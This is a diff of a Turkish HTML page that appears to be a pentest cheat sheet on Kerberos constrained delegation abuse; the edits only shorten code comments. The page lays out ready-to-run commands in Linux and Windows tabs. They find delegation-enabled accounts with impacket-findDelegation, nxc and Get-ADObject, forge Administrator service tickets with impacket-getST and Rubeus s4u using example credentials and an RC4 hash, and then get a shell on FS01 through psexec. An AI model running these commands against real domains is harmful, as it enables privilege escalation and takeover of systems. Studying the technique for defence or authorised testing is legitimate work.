@@ -370,7 +370,7 @@
                 <div class="tab-panel" role="tabpanel" id="panel-linux" aria-labelledby="tab-linux">
           <div class="cmd">
             <h3><span class="n">1</span>Delegation tanımlı hesapları bul</h3>
-            <div class="code" data-lang="bash"><pre><code><span class="cm"># delegation tanımlı bütün hesapları ve delegation türünü listeler</span>
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># delegation tanımlı hesapları listeler</span>
 impacket-findDelegation corp.local/jdoe:'Winter2025!' -dc-ip 10.0.0.10
 
 <span class="cm"># NetExec</span>
@@ -379,7 +379,7 @@ nxc ldap 10.0.0.10 -u jdoe -p 'Winter2025!' --find-delegation</code></pre></div>
 
           <div class="cmd">
             <h3><span class="n">2</span>Administrator adına ticket al</h3>
-            <div class="code" data-lang="bash"><pre><code><span class="cm"># svc_web ile S4U2Self + S4U2Proxy yapar, Administrator adına cifs/fs01 ticket'ı alır</span>
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># Administrator adına cifs/fs01 ticket'ı alır</span>
 impacket-getST -spn cifs/fs01.corp.local -impersonate Administrator -dc-ip 10.0.0.10 corp.local/svc_web:'Web2024!'
 
 <span class="cm"># aynı sunucudaki başka bir servis için (sname şifreli değil)</span>
@@ -388,7 +388,7 @@ impacket-getST -spn cifs/fs01.corp.local -altservice host/fs01.corp.local -imper
 
           <div class="cmd">
             <h3><span class="n">3</span>Ticket'ı kullan</h3>
-            <div class="code" data-lang="bash"><pre><code><span class="cm"># getST'nin kaydettiği ticket</span>
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># ticket'la FS01'e bağlanır</span>
 export KRB5CCNAME=Administrator@cifs_fs01.corp.local@CORP.LOCAL.ccache
 impacket-psexec -k -no-pass fs01.corp.local
 
@@ -401,16 +401,16 @@ nxc smb fs01.corp.local --use-kcache</code></pre></div>
         <div class="tab-panel" role="tabpanel" id="panel-windows" aria-labelledby="tab-windows" hidden>
           <div class="cmd">
             <h3><span class="n">1</span>Delegation tanımlı hesapları bul</h3>
-            <div class="code" data-lang="powershell"><pre><code><span class="cm"># msDS-AllowedToDelegateTo dolu olan hesaplar</span>
+            <div class="code" data-lang="powershell"><pre><code><span class="cm"># delegation tanımlı hesapları listeler</span>
 Get-ADObject -Filter {msDS-AllowedToDelegateTo -like "*"} -Properties msDS-AllowedToDelegateTo |
   Select-Object Name,msDS-AllowedToDelegateTo</code></pre></div>
           </div>
 
           <div class="cmd">
             <h3><span class="n">2</span>Administrator adına ticket al</h3>
-            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: parolanın NT hash'ini (rc4_hmac) ve AES key'lerini hesaplar</span>
+            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: NT hash'i yazar</span>
 Rubeus.exe hash /password:Web2024!
-<span class="cm">:: svc_web için TGT alır, S4U2Self + S4U2Proxy yapar, ticket'ı /ptt ile yükler</span>
+<span class="cm">:: Administrator adına ticket alır ve oturuma yükler</span>
 Rubeus.exe s4u /user:svc_web /rc4:a3b7f0c1d9e24f6b8c5a1e0d7f3b9c42 /impersonateuser:Administrator /msdsspn:cifs/fs01.corp.local /ptt
 
 <span class="cm">:: aynı sunucudaki başka servisler için</span>
@@ -419,7 +419,7 @@ Rubeus.exe s4u /user:svc_web /rc4:a3b7f0c1d9e24f6b8c5a1e0d7f3b9c42 /impersonateu
 
           <div class="cmd">
             <h3><span class="n">3</span>Ticket'ı kullan</h3>
-            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: ticket oturumda yüklü olduğu için parola sorulmaz</span>
+            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: ticket'la FS01'e bağlanır</span>
 dir \\fs01.corp.local\C$
 PsExec.exe \\fs01.corp.local cmd</code></pre></div>
           </div>
